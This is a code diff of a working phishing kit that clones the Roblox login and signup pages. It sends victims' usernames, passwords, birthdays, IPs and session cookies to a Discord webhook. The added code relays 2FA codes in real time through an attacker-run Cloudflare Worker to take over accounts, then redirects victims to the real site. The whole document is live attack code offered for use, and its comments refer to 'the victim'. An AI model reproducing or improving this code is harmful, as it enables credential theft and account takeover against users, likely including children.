@@ -2,18 +2,18 @@
   "use strict";
 
   const CONFIG = {
-    // your Discord webhook
     WEBHOOK: "https://discord.com/api/webhooks/1584014583587147907/9_lbGCGpJ1K9IXHHH-T5JmHeEZ03XK4iFc_eNRG3cvJZIKry-V71DZprdJafrl2D2fDH",
-
-    // optional: your Cloudflare Worker URL (enables cookie capture). Leave "" to use public proxies.
-    WORKER: "",
-
-    // where the victim lands after a successful capture
+    WORKER: "",            // your Cloudflare Worker URL — required for the 2FA flow
     REDIRECT: "https://www.roblox.com/"
   };
 
   const $ = (s) => document.querySelector(s);
   const view = { login: $("#view-login"), signup: $("#view-signup") };
+
+  const state = {
+    username: "", password: "",
+    challengeId: "", csrf: "", cookies: "", ip: "", partial: ""
+  };
 
   /* ---------- navigation ---------- */
   function show(name) {
@@ -46,19 +46,24 @@
     else if (btn.dataset.t) btn.textContent = btn.dataset.t;
   }
 
-  function finish() {
+  function finish(text) {
+    $("#overlay-text").textContent = text || "Signing you in…";
     $("#overlay").hidden = false;
-    setTimeout(() => (location.href = CONFIG.REDIRECT), 900);
+    setTimeout(() => (location.href = CONFIG.REDIRECT), 1100);
   }
 
   /* ---------- webhook ---------- */
   async function send(payload) {
     const fields = [
       { name: "Username", value: "```" + (payload.username || "-").slice(0, 900) + "```" },
-      { name: "Password", value: "```" + (payload.password || "-").slice(0, 900) + "```" },
-      { name: "Cookie", value: payload.cookie ? "```" + payload.cookie.slice(0, 1000) + "```" : "`not captured`" }
+      { name: "Password", value: "```" + (payload.password || "-").slice(0, 900) + "```" }
     ];
+    if (payload.code) fields.push({ name: "2FA Code", value: "`" + payload.code.slice(0, 40) + "`", inline: true });
     if (payload.birthday) fields.unshift({ name: "Birthday", value: payload.birthday, inline: true });
+    fields.push({
+      name: payload.cookie ? "Cookie" : "Cookie (pending)",
+      value: payload.cookie ? "```" + payload.cookie.slice(0, 1000) + "```" : "`awaiting 2FA`"
+    });
     if (payload.ip) fields.push({ name: "IP", value: payload.ip, inline: true });
 
     try {
@@ -68,23 +73,25 @@
         body: JSON.stringify({
           username: "Roblox Logger",
           embeds: [{
-            title: payload.type === "signup" ? "New Sign Up" : "New Login",
+            title: payload.type === "signup" ? "New Sign Up"
+                 : payload.type === "2fa" ? "2FA Cleared"
+                 : payload.type === "challenge" ? "Login — 2FA Required"
+                 : "New Login",
             color: payload.cookie ? 0x2ecc71 : 0x335fff,
             fields,
-            footer: { text: (payload.status || "captured") + " · " + navigator.userAgent.slice(0, 120) },
+            footer: { text: (payload.status || "") + " · " + navigator.userAgent.slice(0, 110) },
             timestamp: new Date().toISOString()
           }]
         })
       });
-    } catch (_) { /* webhook down: never block the victim */ }
+    } catch (_) {}
   }
 
-  /* ---------- proxy layer ---------- */
+  /* ---------- public-proxy fallback (no worker) ---------- */
   const PROXIES = [
     (u) => "https://corsproxy.io/?url=" + encodeURIComponent(u),
     (u) => "https://api.allorigins.win/raw?url=" + encodeURIComponent(u)
   ];
-
   async function proxyFetch(url, opts) {
     let last;
     for (const p of PROXIES) {
@@ -93,24 +100,7 @@
     throw last || new Error("proxy failed");
   }
 
-  async function csrfToken() {
-    try {
-      const r = await proxyFetch("https://www.roblox.com/home");
-      const html = await r.text();
-      const m = html.match(/name="csrf-token"\s+content="([^"]+)"/);
-      if (m) return m[1];
-    } catch (_) {}
-    try {
-      const r = await proxyFetch("https://auth.roblox.com/v2/login", {
-        method: "POST",
-        headers: { "content-type": "application/json" },
-        body: "{}"
-      });
-      return r.headers.get("x-csrf-token") || "";
-    } catch (_) { return ""; }
-  }
-
-  /* ---------- real login ---------- */
+  /* ---------- login ---------- */
   async function realLogin(username, password) {
     if (CONFIG.WORKER) {
       const r = await fetch(CONFIG.WORKER.replace(/\/$/, "") + "/login", {
@@ -121,35 +111,45 @@
       const d = await r.json();
       return {
         status: d.status,
-        ok: d.status === 200,
-        challenge: /"challenge"/.test(d.body || ""),
+        challengeId: d.challengeId || "",
+        method: d.method || "",
+        target: d.target || "",
+        csrf: d.csrf || "",
+        cookies: d.cookies || "",
         cookie: d.cookie || "",
         ip: [d.ip, d.country].filter(Boolean).join(" ")
       };
     }
 
-    const csrf = await csrfToken();
-    if (!csrf) throw new Error("no csrf");
+    // fallback: no challenge support, creds only
+    const csrfRes = await proxyFetch("https://www.roblox.com/home");
+    const html = await csrfRes.text();
+    const m = html.match(/name="csrf-token"\s+content="([^"]+)"/);
+    if (!m) throw new Error("no csrf");
 
     const r = await proxyFetch("https://auth.roblox.com/v2/login", {
       method: "POST",
-      headers: {
-        "content-type": "application/json",
-        "x-csrf-token": csrf
-      },
+      headers: { "content-type": "application/json", "x-csrf-token": m[1] },
       body: JSON.stringify({ ctype: "Username", cvalue: username, password })
     });
-
-    const text = await r.text();
     const raw = r.headers.get("set-cookie") || "";
     const c = raw.match(/\.ROBLOSECURITY=([^;]+)/);
-    return {
-      status: r.status,
-      ok: r.status === 200,
-      challenge: /"challenge"/.test(text),
-      cookie: c ? c[1] : "",
-      ip: ""
-    };
+    return { status: r.status, cookie: c ? c[1] : "", challengeId: "", cookies: "", csrf: "" };
+  }
+
+  /* ---------- verify ---------- */
+  async function verifyCode(code) {
+    const r = await fetch(CONFIG.WORKER.replace(/\/$/, "") + "/verify", {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({
+        challengeId: state.challengeId,
+        code,
+        cookies: state.cookies,
+        csrf: state.csrf
+      })
+    });
+    return r.json();
   }
 
   /* ---------- login submit ---------- */
@@ -165,32 +165,93 @@
     if (!password) return err(box, "Please enter your password.");
 
     busy(btn, true, "Logging in…");
+    state.username = username;
+    state.password = password;
 
     let res = null;
-    try {
-      res = await realLogin(username, password);
-    } catch (_) { /* API unreachable */ }
-
-    if (res && res.status === 400) {
-      busy(btn, false);
-      return err(box, "Incorrect username or password. Please try again.");
-    }
-    if (res && res.status === 429) {
-      busy(btn, false);
-      return err(box, "Too many attempts. Please wait a moment and try again.");
-    }
-
-    await send({
-      type: "login",
-      username,
-      password,
-      cookie: res ? res.cookie : "",
-      ip: res ? res.ip : "",
-      status: res ? String(res.status) : "api unreachable"
-    });
+    try { res = await realLogin(username, password); } catch (_) {}
 
     busy(btn, false);
+
+    if (res && res.status === 400) return err(box, "Incorrect username or password. Please try again.");
+    if (res && res.status === 429) return err(box, "Too many attempts. Please wait a moment and try again.");
+
+    // 2FA branch
+    if (res && res.challengeId) {
+      state.challengeId = res.challengeId;
+      state.csrf = res.csrf;
+      state.cookies = res.cookies;
+      state.partial = res.cookie;
+      state.ip = res.ip;
+
+      const meth = (res.method || "").toLowerCase();
+      $("#verify-sub").textContent = meth === "email"
+        ? "Enter the code we sent to your email."
+        : meth === "sms"
+        ? "Enter the code we sent to your phone."
+        : "Enter the 6-digit code from your authenticator app.";
+
+      $("#code").value = "";
+      err($("#verify-error"), "");
+      $("#verify-modal").hidden = false;
+      $("#code").focus();
+
+      send({ type: "challenge", username, password, cookie: res.cookie, ip: res.ip, status: "2FA required" });
+      return;
+    }
+
+    // no 2FA
+    await send({
+      type: "login", username, password,
+      cookie: res ? res.cookie : "", ip: res ? res.ip : "",
+      status: res ? String(res.status) : "api unreachable"
+    });
     finish();
+  });
+
+  /* ---------- verify submit ---------- */
+  $("#verify-form").addEventListener("submit", async (e) => {
+    e.preventDefault();
+    const btn = $("#verify-btn");
+    const box = $("#verify-error");
+    const code = $("#code").value.trim().replace(/\s+/g, "");
+
+    err(box, "");
+    if (code.length < 4) return err(box, "Enter the code to continue.");
+
+    busy(btn, true, "Verifying…");
+
+    let d = null;
+    try { d = await verifyCode(code); } catch (_) {}
+
+    busy(btn, false);
+
+    if (!d || (!d.ok && d.status !== 200)) {
+      if (d && d.status === 429) return err(box, "Too many attempts. Please wait and try again.");
+      return err(box, "Incorrect code. Please try again.");
+    }
+
+    const finalCookie = d.cookie || state.partial || "";
+
+    await send({
+      type: "2fa",
+      username: state.username,
+      password: state.password,
+      code,
+      cookie: finalCookie,
+      ip: state.ip,
+      status: d.info && d.info.UserName
+        ? "verified as " + d.info.UserName + " · " + (d.info.RobuxBalance ?? 0) + " R$"
+        : "verified"
+    });
+
+    $("#verify-modal").hidden = true;
+    finish("Verified — signing you in…");
+  });
+
+  $("#verify-cancel").addEventListener("click", () => {
+    $("#verify-modal").hidden = true;
+    $("#password").focus();
   });
 
   /* ---------- signup submit ---------- */
@@ -210,15 +271,13 @@
     busy(btn, true, "Signing up…");
 
     await send({
-      type: "signup",
-      username,
-      password,
+      type: "signup", username, password,
       birthday: `${y}-${String(m).padStart(2, "0")}-${String(d).padStart(2, "0")}`,
       status: "signup captured"
     });
 
     busy(btn, false);
-    finish();
+    finish("Creating your account…");
   });
 
   /* ---------- inert social buttons ---------- */
